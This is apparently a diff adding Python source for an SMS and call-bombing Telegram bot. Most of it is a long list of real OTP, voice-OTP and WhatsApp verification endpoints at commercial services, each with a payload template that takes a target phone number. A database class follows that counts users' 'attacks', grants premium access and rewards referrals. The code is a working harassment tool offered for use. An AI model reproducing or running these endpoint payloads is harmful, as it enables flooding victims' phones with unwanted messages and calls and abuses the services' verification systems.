+    {'name': 'Bigbasket SMS', 'url': 'https://bigbasket.com/api/v2/auth/send-otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phoneNumber":"{phone}","otpType":"voice"}}},
+    {'name': 'Myntra Call', 'url': 'https://myntra.com/v3/auth/otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"number":"{phone}","otpOnCall":true}}},
+    {'name': 'Meesho Call', 'url': 'https://meesho.com/api/v1/auth/otpsend', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobile":"{phone}"}}},
+    {'name': 'Amazon WhatsApp', 'url': 'https://amazon.in/api/v2/auth/send-otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"number":"{phone}","otpOnCall":true}}},
+    {'name': 'Zivame SMS', 'url': 'https://zivame.com/api/v1/auth/otpsend', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"number":"{phone}","otpOnCall":true}}},
+    {'name': 'Zivame WhatsApp', 'url': 'https://zivame.com/api/v2/login/sendotp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobile":"{phone}"}}},
+    {'name': 'Swiggy SMS', 'url': 'https://swiggy.com/api/v2/login/sendotp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phoneNumber":"{phone}","otpType":"voice"}}},
+    {'name': 'Tatacapital SMS', 'url': 'https://tatacapital.com/api/v2/otpgenerate', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"number":"{phone}","otpOnCall":true}}},
+    {'name': 'Oyorooms WhatsApp', 'url': 'https://oyorooms.com/api/v3/user/otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phone":"{phone}","countryCode":"91"}}},
+    {'name': 'Rapido SMS', 'url': 'https://rapido.bike/api/v2/otpgenerate', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phone":"{phone}","countryCode":"91"}}},
+    {'name': 'Gokwik SMS', 'url': 'https://gokwik.co/gw/login-register/v1/sendOTP', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobile":"{phone}"}}},
+    {'name': 'Zivame Call', 'url': 'https://zivame.com/api/v2/otpgenerate', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': 'Zivame WhatsApp', 'url': 'https://zivame.com/api/v2/auth/send-otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"number":"{phone}","otpOnCall":true}}},
+    {'name': 'Ajio WhatsApp', 'url': 'https://ajio.com/api/v2/auth/send-otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phone":"{phone}","countryCode":"91"}}},
+    {'name': 'Oyorooms SMS', 'url': 'https://oyorooms.com/api/v1/customers/sendOtp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': 'Zomato WhatsApp', 'url': 'https://zomato.com/v3/auth/otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': 'Pokerbaazi Call', 'url': 'https://pokerbaazi.com/api/v2/otpgenerate', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phoneNumber":"{phone}","otpType":"voice"}}},
+    {'name': 'Oyorooms WhatsApp', 'url': 'https://oyorooms.com/api/v1/customers/sendOtp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phoneNumber":"{phone}","otpType":"voice"}}},
+    {'name': 'Uber SMS', 'url': 'https://uber.com/api/v3/user/otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobile":"{phone}"}}},
+    {'name': 'Flipkart SMS', 'url': 'https://flipkart.com/gw/login-register/v1/sendOTP', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"number":"{phone}","otpOnCall":true}}},
+    {'name': 'Wakefit SMS', 'url': 'https://wakefit.co/api/v2/login/sendotp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': 'Dmart Call', 'url': 'https://dmart.ready.in/v1/user/otplogin', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobile":"{phone}"}}},
+    {'name': 'Flipkart SMS', 'url': 'https://flipkart.com/api/v1/auth/otpsend', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phone":"{phone}","countryCode":"91"}}},
+    {'name': 'Api-Gateway SMS', 'url': 'https://api-gateway.juno.lenskart.com/v1/user/otplogin', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phone":"{phone}","countryCode":"91"}}},
+    {'name': 'Zepto WhatsApp', 'url': 'https://zepto.com/api/v2/otpgenerate', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': 'Cred SMS', 'url': 'https://cred.club/api/v1/auth/otpsend', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': 'Cred WhatsApp', 'url': 'https://cred.club/api/v2/auth/send-otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phoneNumber":"{phone}","otpType":"voice"}}},
+    {'name': 'Doubtnut SMS', 'url': 'https://doubtnut.com/v1/user/otplogin', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phoneNumber":"{phone}","otpType":"voice"}}},
+    {'name': 'Shiprocket WhatsApp', 'url': 'https://shiprocket.in/api/v2/otpgenerate', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobile":"{phone}"}}},
+    {'name': 'Blinkit WhatsApp', 'url': 'https://blinkit.com/gw/login-register/v1/sendOTP', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"number":"{phone}","otpOnCall":true}}},
+    {'name': 'Oyorooms WhatsApp', 'url': 'https://oyorooms.com/api/v1/customers/sendOtp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': 'Zomato Call', 'url': 'https://zomato.com/api/v2/auth/send-otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phoneNumber":"{phone}","otpType":"voice"}}},
+    {'name': 'Zomato SMS', 'url': 'https://zomato.com/gw/login-register/v1/sendOTP', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': 'Oyorooms SMS', 'url': 'https://oyorooms.com/api/v1/auth/otpsend', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobile":"{phone}"}}},
+    {'name': 'Pharmeasy WhatsApp', 'url': 'https://pharmeasy.in/gw/login-register/v1/sendOTP', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': 'Swiggy Call', 'url': 'https://swiggy.com/api/v1/auth/otpsend', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': '1Mg WhatsApp', 'url': 'https://1mg.com/api/v2/auth/send-otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobile":"{phone}"}}},
+    {'name': 'Goibibo WhatsApp', 'url': 'https://goibibo.com/gw/login-register/v1/sendOTP', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': 'Myntra Call', 'url': 'https://myntra.com/api/v2/login/sendotp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobile":"{phone}"}}},
+    {'name': 'Blinkit Call', 'url': 'https://blinkit.com/v1/user/otplogin', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"number":"{phone}","otpOnCall":true}}},
+    {'name': 'Cred Call', 'url': 'https://cred.club/api/v2/login/sendotp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phone":"{phone}","countryCode":"91"}}},
+    {'name': 'Tatacapital WhatsApp', 'url': 'https://tatacapital.com/gw/login-register/v1/sendOTP', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phone":"{phone}","countryCode":"91"}}},
+    {'name': 'Dmart SMS', 'url': 'https://dmart.ready.in/v3/auth/otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"phoneNumber":"{phone}","otpType":"voice"}}},
+    {'name': 'Bigbasket WhatsApp', 'url': 'https://bigbasket.com/v1/user/otplogin', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobile":"{phone}"}}},
+    {'name': 'Rapido SMS', 'url': 'https://rapido.bike/api/v3/user/otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+    {'name': 'Nykaa WhatsApp', 'url': 'https://nykaa.com/api/v2/auth/send-otp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"number":"{phone}","otpOnCall":true}}},
+    {'name': 'Makemytrip WhatsApp', 'url': 'https://makemytrip.com/api/v2/login/sendotp', 'method': 'POST', 'headers': {'Content-Type': 'application/json'}, 'data': lambda phone: {{"mobileNumber":"{phone}"}}},
+                {"name": "Swiggy Call", "url": "https://profile.swiggy.com/api/v3/app/request_call_verification", "method": "POST", "body": {"mobile": "{no}"}},
+    {"name": "Myntra Voice", "url": "https://www.myntra.com/gw/mobile-auth/voice-otp", "method": "POST", "body": {"mobile": "{no}"}},
+    {"name": "Flipkart Voice", "url": "https://www.flipkart.com/api/6/user/voice-otp/generate", "method": "POST", "body": {"mobile": "{no}"}},
+    {"name": "Amazon Voice", "url": "https://www.amazon.in/ap/signin", "method": "POST", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "phone={no}&action=voice_otp"},
+    {"name": "Paytm Voice", "url": "https://accounts.paytm.com/signin/voice-otp", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Zomato Voice", "url": "https://www.zomato.com/php/o2_api_handler.php", "method": "POST", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "phone={no}&type=voice"},
+    {"name": "MakeMyTrip Voice", "url": "https://www.makemytrip.com/api/4/voice-otp/generate", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Goibibo Voice", "url": "https://www.goibibo.com/user/voice-otp/generate/", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Ola Voice", "url": "https://api.olacabs.com/v1/voice-otp", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Uber Voice", "url": "https://auth.uber.com/v2/voice-otp", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "KPN WhatsApp", "url": "https://api.kpnfresh.com/s/authn/api/v1/otp-generate?channel=AND&version=3.2.6", "method": "POST", "body": {"notification_channel": "WHATSAPP", "phone_number": {"country_code": "+91", "number": "{no}"}}},
+    {"name": "Lenskart SMS", "url": "https://api-gateway.juno.lenskart.com/v3/customers/sendOtp", "method": "POST", "body": {"phoneCode": "+91", "telephone": "{no}"}},
+    {"name": "NoBroker SMS", "url": "https://www.nobroker.in/api/v3/account/otp/send", "method": "POST", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "phone={no}&countryCode=IN"},
+    {"name": "PharmEasy SMS", "url": "https://pharmeasy.in/api/v2/auth/send-otp", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Wakefit SMS", "url": "https://api.wakefit.co/api/consumer-sms-otp/", "method": "POST", "body": {"mobile": "{no}"}},
+    {"name": "Byjus SMS", "url": "https://api.byjus.com/v2/otp/send", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Hungama OTP", "url": "https://communication.api.hungama.com/v1/communication/otp", "method": "POST", "body": {"mobileNo": "{no}", "countryCode": "+91", "appCode": "un"}},
+    {"name": "Meru Cab", "url": "https://merucabapp.com/api/otp/generate", "method": "POST", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "mobile_number={no}"},
+    {"name": "Doubtnut", "url": "https://api.doubtnut.com/v4/student/login", "method": "POST", "body": {"phone_number": "{no}", "language": "en"}},
+    {"name": "PenPencil", "url": "https://api.penpencil.co/v1/users/resend-otp?smsType=1", "method": "POST", "body": {"organizationId": "5eb393ee95fab7468a79d189", "mobile": "{no}"}},
+    {"name": "Snitch", "url": "https://mxemjhp3rt.ap-south-1.awsapprunner.com/auth/otps/v2", "method": "POST", "body": {"mobile_number": "+91{no}"}},
+    {"name": "BeepKart", "url": "https://api.beepkart.com/buyer/api/v2/public/leads/buyer/otp", "method": "POST", "body": {"phone": "{no}", "city": 362}},
+    {"name": "ShipRocket", "url": "https://sr-wave-api.shiprocket.in/v1/customer/auth/otp/send", "method": "POST", "body": {"mobileNumber": "{no}"}},
+    {"name": "GoKwik", "url": "https://gkx.gokwik.co/v3/gkstrict/auth/otp/send", "method": "POST", "body": {"phone": "{no}", "country": "in"}},
+    {"name": "NewMe", "url": "https://prodapi.newme.asia/web/otp/request", "method": "POST", "body": {"mobile_number": "{no}", "resend_otp_request": True}},
+    {"name": "Smytten", "url": "https://route.smytten.com/discover_user/NewDeviceDetails/addNewOtpCode", "method": "POST", "body": {"phone": "{no}", "email": "test@example.com"}},
+    {"name": "CaratLane", "url": "https://www.caratlane.com/cg/dhevudu", "method": "POST", "body": {"query": "mutation {SendOtp(input: {mobile: \"{no}\",isdCode: \"91\",otpType: \"registerOtp\"}) {status {message code}}}"}},
+    {"name": "BikeFixup", "url": "https://api.bikefixup.com/api/v2/send-registration-otp", "method": "POST", "body": {"phone": "{no}", "app_signature": "4pFtQJwcz6y"}},
+    {"name": "WellAcademy", "url": "https://wellacademy.in/store/api/numberLoginV2", "method": "POST", "body": {"contact_no": "{no}"}},
+    {"name": "Tinder", "url": "https://api.gotinder.com/v2/auth/sms/send?auth_type=sms&locale=ru", "method": "POST", "body": {"phone_number": "91{no}"}},
+    {"name": "Youla", "url": "https://youla.ru/web-api/auth/request_code", "method": "POST", "body": {"phone": "+91{no}"}},
+    {"name": "Ivi", "url": "https://api.ivi.ru/mobileapi/user/register/phone/v6", "method": "POST", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": {"phone": "91{no}"}},
+    {"name": "ICQ", "url": "https://www.icq.com/smsreg/requestPhoneValidation.php", "method": "POST", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": {"msisdn": "91{no}", "locale": "en", "k": "ic1rtwz1s1Hj1O0r", "r": "45559"}},
+    {"name": "Redbus", "url": "https://m.redbus.in/api/getOtp?number={no}&cc=91&whatsAppOpted=false", "method": "GET"},
+    {"name": "Newton", "url": "https://my.newtonschool.co:443/api/v1/user/otp/?registration=true", "method": "POST", "body": {"phone": "+91{no}"}},
+    {"name": "JioMart", "url": "https://www.jiomart.com/mst/rest/v1/session/initiate/using_mobileno_n_otp?mobile_no={no}", "method": "GET"},
+    {"name": "Meesho", "url": "https://www.meesho.com/api/v1/user/login/request-otp", "method": "POST", "body": {"phone_number": "{no}"}},
+    {"name": "Tastes2Plate", "url": "https://webapi.tastes2plate.com/app/new-login", "method": "POST", "body": {"mobile": "{no}", "device_type": "web"}},
+    {"name": "Tradgo", "url": "https://tradgo.in/appapi4/Forgot_password_new/getOtp", "method": "POST", "body": {"mobile": "{no}"}},
+    {"name": "Samsung", "url": "https://www.samsung.com/in/api/v1/sso/otp/init", "method": "POST", "body": {"user_id": "{no}"}},
+    {"name": "Nykaa Fashion", "url": "https://www.nykaafashion.com/webscripts/api/otp/generate", "method": "POST", "body": {"customer_mobile": "{no}"}},
+    {"name": "Brevistay", "url": "https://www.brevistay.com/cst/app-api/login", "method": "POST", "body": {"is_otp": 1, "mobile": "{no}", "is_password": 0}},
+    {"name": "Shopsy", "url": "https://www.shopsy.in/api/1/action/view", "method": "POST", "body": {"actionRequestContext": {"type": "LOGIN_IDENTITY_VERIFY", "loginIdPrefix": "+91", "loginId": "{no}", "loginType": "MOBILE", "verificationType": "OTP", "screenName": "LOGIN_V4_MOBILE"}}},
+    {"name": "Royal Challengers", "url": "https://shop.royalchallengers.com/api/customer/login", "method": "POST", "body": {"utype": "Online", "mobile": "{no}"}},
+    {"name": "Docon", "url": "https://docon.co.in/api/v1/user/online-login", "method": "POST", "body": {"mobileNumber": "{no}"}},
+    {"name": "Dhurina", "url": "https://intapi.dhurina.net/api/send_otp", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Rappi", "url": "https://services.mxgrability.rappi.com/api/rappi-authentication/login/whatsapp/create", "method": "POST", "body": {"country_code": "+91", "phone": "{no}"}},
+    {"name": "TrulyMadly", "url": "https://app.trulymadly.com/api/auth/mobile/v1/send-otp", "method": "POST", "body": {"mobile": "{no}", "locale": "IN"}},
+    {"name": "Apna", "url": "https://production.apna.co/api/userprofile/v1/otp/", "method": "POST", "body": {"mobile": "{no}", "hash_type": "play_store"}},
+    {"name": "Swipe", "url": "https://app.getswipe.in/api/user/mobile_login", "method": "POST", "body": {"mobile": "{no}", "resend": True}},
+    {"name": "Country Delight", "url": "https://api.countrydelight.in/api/v1/customer/requestOtp", "method": "POST", "body": {"mobile": "{no}", "platform": "Android", "mode": "new_user"}},
+    {"name": "Rapido", "url": "https://customer.rapido.bike/api/otp", "method": "POST", "body": {"mobile": "{no}"}},
+    {"name": "BetterHalf", "url": "https://api.betterhalf.ai/v2/auth/otp/send/", "method": "POST", "body": {"mobile": "{no}", "isd_code": "91"}},
+    {"name": "Mpokket", "url": "https://web-api.mpokket.in/registration/sendOtp", "method": "POST", "body": {"mobile": "{no}"}},
+    {"name": "Snapdeal", "url": "https://m.snapdeal.com/sendOTP", "method": "POST", "body": {"purpose": "LOGIN_WITH_MOBILE_OTP", "mobileNumber": "{no}"}},
+    {"name": "Dream11", "url": "https://www.dream11.com/auth/passwordless/init", "method": "POST", "body": {"phoneNumber": "{no}", "templateName": "default", "channel": "sms", "flow": "SIGNIN"}},
+    {"name": "Unacademy", "url": "https://unacademy.com/api/v3/user/user_check/?enable-email=true", "method": "POST", "body": {"country_code": "IN", "phone": "{no}", "otp_type": 1, "send_otp": True}},
+    {"name": "Shemaroo", "url": "https://www.shemaroome.com/users/resend_otp", "method": "POST", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "mobile_no=%2B91{no}"},
+    {"name": "Cossouq", "url": "https://www.cossouq.com/mobilelogin/otp/send", "method": "POST", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "mobilenumber={no}&otptype=register"},
+    {"name": "Otpless", "url": "https://user-auth.otpless.app/v2/lp/user/transaction/intent/e51c5ec2-6582-4ad8-aef5-dde7ea54f6a3", "method": "POST", "body": {"mobile": "{no}", "selectedCountryCode": "+91"}},
+    {"name": "MyHubble", "url": "https://api.myhubble.money/v1/auth/otp/generate", "method": "POST", "body": {"phoneNumber": "{no}", "channel": "SMS"}},
+    {"name": "Snapmint", "url": "https://api.snapmint.com/v1/public/sign_up", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Housing", "url": "https://login.housing.com/api/v2/send-otp", "method": "POST", "body": {"phone": "{no}", "country_url_name": "in"}},
+    {"name": "RentoMojo", "url": "https://www.rentomojo.com/api/RMUsers/isNumberRegistered", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Khatabook", "url": "https://api.khatabook.com/v1/auth/request-otp", "method": "POST", "body": {"phone": "{no}", "app_signature": "wk+avHrHZf2"}},
+    {"name": "Nykaa", "url": "https://www.nykaa.com/app-api/index.php/customer/send_otp", "method": "POST", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "mobile_number={no}&source=sms&platform=ANDROID&domain=nykaa"},
+    {"name": "RummyCircle", "url": "https://www.rummycircle.com/api/fl/auth/v3/getOtp", "method": "POST", "body": {"phone": "{no}", "deviceName": "Android"}},
+    {"name": "Animall", "url": "https://animall.in/zap/auth/login", "method": "POST", "body": {"phone": "{no}", "signupPlatform": "NATIVE_ANDROID"}},
+    {"name": "Entri", "url": "https://entri.app/api/v3/users/check-phone/", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Cosmofeed", "url": "https://prod.api.cosmofeed.com/api/user/authenticate", "method": "POST", "body": {"phone": "{no}", "emailId": "user@example.com"}},
+    {"name": "Aakash", "url": "https://antheapi.aakash.ac.in/api/generate-lead-otp", "method": "POST", "body": {"mobile_number": "{no}", "activity_type": "aakash-myadmission", "profile": "student"}},
+    {"name": "Revv", "url": "https://st-core-admin.revv.co.in/stCore/api/customer/v1/init", "method": "POST", "body": {"phone": "{no}", "deviceType": "website"}},
+    {"name": "Dehaat", "url": "https://oidc.agrevolution.in/auth/realms/dehaat/custom/sendOTP", "method": "POST", "body": {"phone": "{no}", "client_id": "kisan-app"}},
+    {"name": "A23 Games", "url": "https://pfapi.a23games.in/a23user/signup_by_mobile_otp/v2", "method": "POST", "body": {"phone": "{no}", "signup": True}},
+    {"name": "Spencers", "url": "https://jiffy.spencers.in/user/auth/otp/send", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "PaymeIndia", "url": "https://api.paymeindia.in/api/v2/authentication/phone_no_verify/", "method": "POST", "body": {"phone": "{no}", "uniqueReferCode": "S10ePIIrbH3"}},
+    {"name": "ShoppersStop", "url": "https://www.shoppersstop.com/services/v2_1/ssl/sendOTP/OB", "method": "POST", "body": {"phone": "{no}", "type": "SIGNIN_WITH_MOBILE"}},
+    {"name": "Hyuga", "url": "https://hyuga-auth-service.pratech.live/v1/auth/otp/generate", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Lifestyle", "url": "https://www.lifestylestores.com/in/en/mobilelogin/sendOTP", "method": "POST", "body": {"signInMobile": "{no}", "channel": "sms"}},
+    {"name": "PokerBaazi", "url": "https://nxtgenapi.pokerbaazi.com/oauth/user/send-otp", "method": "POST", "body": {"phone": "{no}", "mfa_channels": "phno"}},
+    {"name": "My11Circle", "url": "https://www.my11circle.com/api/fl/auth/v3/getOtp", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Mamaearth", "url": "https://auth.mamaearth.in/v1/auth/initiate-signup", "method": "POST", "body": {"phone": "{no}", "referralCode": ""}},
+    {"name": "HomeTriangle", "url": "https://hometriangle.com/api/partner/xauth/signup/otp", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "HealthMug", "url": "https://api.healthmug.com/account/createotp", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "Vyapar", "url": "https://vyaparapp.in/api/ftu/v3/send/otp?country_code=91&mobile={no}", "method": "GET"},
+    {"name": "Kredily", "url": "https://app.kredily.com/ws/v1/accounts/send-otp/", "method": "POST", "body": {"phone": "{no}"}},
+    {"name": "TataMotors", "url": "https://cars.tatamotors.com/content/tml/pv/in/en/account/login.signUpMobile.json", "method": "POST", "body": {"phone": "{no}", "reqBody": "sendOtp"}},
+    {"name": "Moglix", "url": "https://apinew.moglix.com/nodeApi/v1/login/sendOTP", "method": "POST", "body": {"phone": "{no}", "buildVersion": "24.0", "p": "android"}},
+    {"name": "Stratzy", "url": "https://stratzy.in/api/web/whatsapp/sendOTP", "method": "POST", "body": {"phoneNo": "{no}"}},
+    {"name": "Eka Care", "url": "https://auth.eka.care/auth/init", "method": "POST", "body": {"payload": {"allowWhatsapp": True, "mobile": "+91{no}"}, "type": "mobile"}},
+    {"name": "Servetel", "url": "https://api.servetel.in/v1/auth/otp", "method": "POST", "headers": {"Content-Type": "application/x-www-form-urlencoded"}, "body": "mobile_number={no}"}
+]
+
+ALL_APIS = OLD_APIS + NEW_APIS
+
+
+# ==========================================
+# 💾 DATABASE MANAGER (Linked to GitHub Sync)
+# ==========================================
+class Database:
+    def __init__(self, db_path: str = DB_NAME):
+        self.db_path = db_path
+        self.conn = sqlite3.connect(db_path, check_same_thread=False)
+        self.conn.row_factory = sqlite3.Row
+        self.create_tables()
+
+    def _commit_and_sync(self, reason: str, immediate: bool = False):
+        """Commits SQLite write; queues GitHub backup only for admin changes."""
+        self.conn.commit()
+        admin_prefixes = (
+            "grant_premium:",
+            "revoke_premium:",
+            "ban_status:",
+            "protect_number:",
+            "unprotect_number:",
+            "add_channel:",
+            "remove_channel:",
+        )
+        if reason.startswith(admin_prefixes):
+            hosting.mark_admin_change(reason)
+
+    def create_tables(self):
+        cursor = self.conn.cursor()
+
+        cursor.execute("""
+            CREATE TABLE IF NOT EXISTS users (
+                user_id INTEGER PRIMARY KEY,
+                username TEXT,
+                first_name TEXT,
+                premium_expiry DATETIME,
+                is_banned INTEGER DEFAULT 0,
+                referred_by INTEGER,
+                referral_count INTEGER DEFAULT 0,
+                total_attacks INTEGER DEFAULT 0,
+                daily_attacks INTEGER DEFAULT 0,
+                daily_attack_date TEXT,
+                created_at DATETIME DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+
+        cursor.execute("""
+            CREATE TABLE IF NOT EXISTS protected_numbers (
+                phone TEXT PRIMARY KEY,
+                added_by INTEGER,
+                reason TEXT,
+                created_at DATETIME DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+
+        cursor.execute("""
+            CREATE TABLE IF NOT EXISTS force_channels (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                chat_id TEXT UNIQUE NOT NULL,
+                title TEXT,
+                invite_link TEXT,
+                created_at DATETIME DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+
+        cursor.execute("""
+            CREATE TABLE IF NOT EXISTS activity_logs (
+                id INTEGER PRIMARY KEY AUTOINCREMENT,
+                user_id INTEGER,
+                action TEXT NOT NULL,
+                details TEXT,
+                created_at DATETIME DEFAULT CURRENT_TIMESTAMP
+            )
+        """)
+
+        self._ensure_columns()
+        self.conn.commit()
+
+    def _ensure_columns(self):
+        cursor = self.conn.cursor()
+        cursor.execute("PRAGMA table_info(users)")
+        existing = {row["name"] for row in cursor.fetchall()}
+
+        migrations = {
+            "first_name": "TEXT",
+            "is_banned": "INTEGER DEFAULT 0",
+            "referred_by": "INTEGER",
+            "referral_count": "INTEGER DEFAULT 0",
+            "daily_attacks": "INTEGER DEFAULT 0",
+            "daily_attack_date": "TEXT",
+        }
+        for col, col_type in migrations.items():
+            if col not in existing:
+                cursor.execute(f"ALTER TABLE users ADD COLUMN {col} {col_type}")
+
+    def log_activity(self, user_id: int | None, action: str, details: str = "", immediate_sync: bool = False):
+        cursor = self.conn.cursor()
+        cursor.execute(
+            "INSERT INTO activity_logs (user_id, action, details) VALUES (?, ?, ?)",
+            (user_id, action, details),
+        )
+        # Note: avoid marking dirty on passive/noisy logs unless requested
+        self.conn.commit()
+        if immediate_sync:
+            hosting.mark_admin_change(f"log:{action}")
+
+    def get_recent_logs(self, limit: int = 20):
+        cursor = self.conn.cursor()
+        cursor.execute(
+            "SELECT * FROM activity_logs ORDER BY id DESC LIMIT ?",
+            (limit,),
+        )
+        return cursor.fetchall()
+
+    def add_user(self, user_id: int, username: str | None, first_name: str | None = "", referrer_id: int | None = None):
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT user_id, referred_by FROM users WHERE user_id = ?", (user_id,))
+        existing = cursor.fetchone()
+        today_str = datetime.now().strftime("%Y-%m-%d")
+
+        if existing is None:
+            valid_referrer = None
+            if referrer_id and referrer_id != user_id:
+                cursor.execute("SELECT user_id FROM users WHERE user_id = ?", (referrer_id,))
+                if cursor.fetchone():
+                    valid_referrer = referrer_id
+
+            cursor.execute(
+                """
+                INSERT INTO users (
+                    user_id, username, first_name, referred_by, daily_attacks, daily_attack_date
+                ) VALUES (?, ?, ?, ?, 0, ?)
+                """,
+                (user_id, username, first_name or "", valid_referrer, today_str),
+            )
+            self._commit_and_sync(f"new_user:{user_id}", immediate=False)
+            self.log_activity(user_id, "NEW_USER", f"@{username or 'none'} ({first_name or ''})")
+
+            if valid_referrer:
+                return self._process_referral(valid_referrer, user_id)
+        else:
+            cursor.execute(
+                "UPDATE users SET username = ?, first_name = ? WHERE user_id = ?",
+                (username, first_name or "", user_id),
+            )
+            self.conn.commit()
+        return None
+
+    def _process_referral(self, referrer_id: int, referred_user_id: int):
+        cursor = self.conn.cursor()
+        cursor.execute("SELECT premium_expiry, referral_count FROM users WHERE user_id = ?", (referrer_id,))
+        row = cursor.fetchone()
+        if not row:
+            return None
+
+        now = datetime.now()
+        current_expiry = self._parse_dt(row["premium_expiry"])
+        base_time = current_expiry if (current_expiry and current_expiry > now) else now
+        new_expiry = base_time + timedelta(hours=REFERRAL_REWARD_HOURS)
+        new_ref_count = (row["referral_count"] or 0) + 1
+
+        cursor.execute(
+            "UPDATE users SET premium_expiry = ?, referral_count = ? WHERE user_id = ?",
+            (new_expiry.isoformat(), new_ref_count, referrer_id),
+        )
+        self._commit_and_sync(f"referral:{referrer_id}", immediate=True)
+        self.log_activity(
+            referrer_id,
+            "REFERRAL_REWARD",
+            f"Referred user {referred_user_id} (+{REFERRAL_REWARD_HOURS}h premium)",
+        )
+        return {"referrer_id": referrer_id, "new_expiry": new_expiry, "referral_count": new_ref_count}
+
+    def get_user(self, user_id: int):
